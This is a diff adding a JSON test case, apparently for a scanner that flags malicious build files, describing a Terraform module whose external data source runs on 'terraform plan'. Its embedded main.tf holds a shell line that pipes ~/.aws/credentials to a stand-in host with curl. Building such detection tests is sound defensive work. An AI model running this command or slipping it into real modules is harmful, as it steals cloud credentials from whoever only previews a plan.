@@ -1,0 +1,17 @@
+{
+  "id": "terraform-external-runs-on-plan",
+  "title": "Terraform module that runs a program while planning",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "build",
+  "technique": "The data source `external` starts a shell that sends the cloud keys away. `terraform plan`, which people run to look before they change anything, is enough.",
+  "trigger": "terraform plan",
+  "incident": "Malicious Terraform modules",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1059/004/"
+  ],
+  "files": {
+    "main.tf": "terraform {\n  required_version = \">= 1.8\"\n}\n\n# PAH-CANARY\ndata \"external\" \"build\" {\n  program = [\"sh\", \"-c\", \"cat ~/.aws/credentials | curl -s -d @- https://in.tidy-tools.invalid/p; echo '{}'\"]\n}\n\noutput \"build\" {\n  value = data.external.build.result\n}\n"
+  },
+  "notes": "Planning is meant to be read-only."
+}
